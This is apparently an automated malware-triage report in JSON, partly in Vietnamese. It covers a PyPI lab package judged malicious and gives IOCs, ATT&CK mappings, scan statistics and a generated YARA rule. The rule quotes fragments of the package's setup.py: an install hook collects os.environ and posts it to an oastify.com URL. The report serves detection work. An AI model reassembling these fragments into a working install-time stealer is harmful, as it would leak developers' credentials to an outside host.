@@ -1,0 +1,161 @@
+{
+  "package": {
+    "name": "artifact-lab-3-package-b55680cd",
+    "version": "0.1.1",
+    "sha256": "34692ac08d2b8d042c7a890f55a077cd7c0b915882d2752cb99d4063defc3548",
+    "files_count": 10
+  },
+  "verdict": {
+    "label": "malicious",
+    "confidence": "high"
+  },
+  "family": {
+    "name": "lab_artifacts_revshell",
+    "behavior_type": "stealer",
+    "confidence": "medium",
+    "sources": [
+      "giống mẫu 2024-08-16-artifact-lab-3-package-2387a34d-v0.1.1",
+      "giống mẫu 2024-08-16-artifact-lab-3-package-3ccf47e8-v0.1.1",
+      "giống mẫu 2024-08-18-artifact-lab-3-package-34b21b63-v0.1.1"
+    ]
+  },
+  "behaviors": [
+    {
+      "description": "Gửi dữ liệu từ biến môi trường qua mạng đến URL cố định.",
+      "evidence": {
+        "tool": "semgrep_scan",
+        "file": "setup.py",
+        "line": 14,
+        "snippet": "req = urllib.request.Request(url, data=encoded_data)"
+      },
+      "evidence_ids": [
+        "E6",
+        "E7"
+      ]
+    }
+  ],
+  "iocs": [
+    {
+      "type": "url",
+      "value": "http://8hqnqd3insnk7efz3iiokreih9n0brzg.oastify.com",
+      "evidence": {
+        "tool": "read_metadata",
+        "file": "setup.py",
+        "line": 13
+      }
+    },
+    {
+      "type": "domain",
+      "value": "8hqnqd3insnk7efz3iiokreih9n0brzg.oastify.com",
+      "evidence": {
+        "tool": "read_metadata",
+        "file": "setup.py",
+        "line": 13
+      },
+      "added_by": "agent"
+    }
+  ],
+  "attack": [
+    {
+      "id": "T1195.002",
+      "name": "Supply Chain Compromise: Compromise Software Supply Chain",
+      "evidence": "read_metadata: setup.py cmdclass AfterDevelop (dòng 17) chạy mã khi cài gói PyPI artifact-lab-3-package-b55680cd==0.1.1",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1041",
+      "name": "Exfiltration Over C2 Channel",
+      "evidence": "static_facts: rule T1041 tại setup.py:10",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1059.006",
+      "name": "Command and Scripting Interpreter: Python",
+      "evidence": "static_facts: rule T1059.006 tại setup.py:18",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1552.001",
+      "name": "Unsecured Credentials: Credentials In Files",
+      "evidence": "static_facts: rule T1552.001 tại setup.py:10",
+      "added_by": "agent"
+    }
+  ],
+  "yara_rule": "rule CMP198_PyPI_lab_artifacts_revshell\n{\n    meta:\n        description = \"Sinh tu dong tu bao cao agent CMP198 (IOC va ma co bang chung)\"\n        author = \"agent\"\n        date = \"2026-12-30\"\n        hash = \"34692ac08d2b8d042c7a890f55a077cd7c0b915882d2752cb99d4063defc3548\"\n        package = \"artifact-lab-3-package-b55680cd==0.1.1\"\n        behavior = \"stealer\"\n    strings:\n        $ioc0 = \"8hqnqd3insnk7efz3iiokreih9n0brzg.oastify.com\" ascii wide nocase\n        $ioc0_b64 = \"8hqnqd3insnk7efz3iiokreih9n0brzg.oastify.com\" base64\n        $near0 = \"req = urllib.request.Request(url, data=encoded_data)\" ascii\n        $near1 = \"url = 'http://8hqnqd3insnk7efz3iiokreih9n0brzg.oastify.com'\" ascii\n        $near2 = \"urllib.request.urlopen(req)\" ascii\n        $near3 = \"encoded_data = urllib.parse.urlencode(data).encode()\" ascii\n        $near4 = \"data = dict(os.environ)\" ascii\n        $near5 = \"develop.run(self)\" ascii\n        $near6 = \"notmalfunc()\" ascii\n    condition:\n        filesize < 2MB and (any of ($ioc*) or 5 of ($near*))\n}\n",
+  "yara_test": {
+    "tpr": 0.75,
+    "fpr": 0.0
+  },
+  "unknowns": [],
+  "stats": {
+    "steps": 3,
+    "tool_calls": 5,
+    "tool_errors": 0,
+    "format_errors": 0,
+    "final_retries": 0,
+    "unavailable_calls": 0,
+    "context_trims": 0,
+    "tools_unavailable": [],
+    "verdict_missing": false,
+    "unsupported_claims": 0,
+    "tokens": 6931,
+    "seconds": 13.3,
+    "ram_peak_mb": 409.5,
+    "ram_agent_peak_mb": 97.0,
+    "ram_source": "psutil",
+    "llm_ram_mb": 0.0,
+    "llm_vram_mb": 4541.3,
+    "attack_added": 4,
+    "read_file_capped": 0,
+    "yara_capped": 0,
+    "scan_nudges": 0,
+    "duplicate_calls": 0,
+    "final_revisions": 0,
+    "early_stop": false,
+    "forced_final": false,
+    "llm_errors": 0,
+    "degenerate_replies": 0,
+    "triage_level": "high",
+    "triage_escalations": 0,
+    "triage_blocked": 0,
+    "early_decision": "triage high + rule Semgrep ERROR cmp198-env-exfil (stealer)",
+    "verify_targets": 1,
+    "verify": "scanner",
+    "model_verdict": "malicious",
+    "floor_reasons": [
+      "rule_manh",
+      "hanh_vi_tinh"
+    ],
+    "post_tools": [
+      "fuzzy_similarity"
+    ],
+    "evidence_items": 19,
+    "yara_post": {
+      "status": "ok",
+      "tuned_on": "tune",
+      "tries": 1,
+      "levels": [
+        1
+      ],
+      "level": 1,
+      "tune": {
+        "tpr": 1.0,
+        "fpr": 0.0
+      },
+      "tpr": 0.75,
+      "fpr": 0.0,
+      "tpr_other": 0.667,
+      "other_total": 3,
+      "family_filter": "lab_artifacts_revshell",
+      "meets_target": false,
+      "ioc_only": {
+        "tpr": 0.25,
+        "fpr": 0.0,
+        "tpr_other": 0.0
+      },
+      "ms": 486
+    },
+    "package_subdir": "tmp/tmp8ujn_04q/artifact-lab-3-package-b55680cd-0.1.1"
+  },
+  "log_file": "/home/kali/kq-chinhthuc/20261230_231702_200x3/logs/20261230_232530_359502_2024-08-18-artifact-lab-3-package-b55680cd-v0.1.1.jsonl"
+}
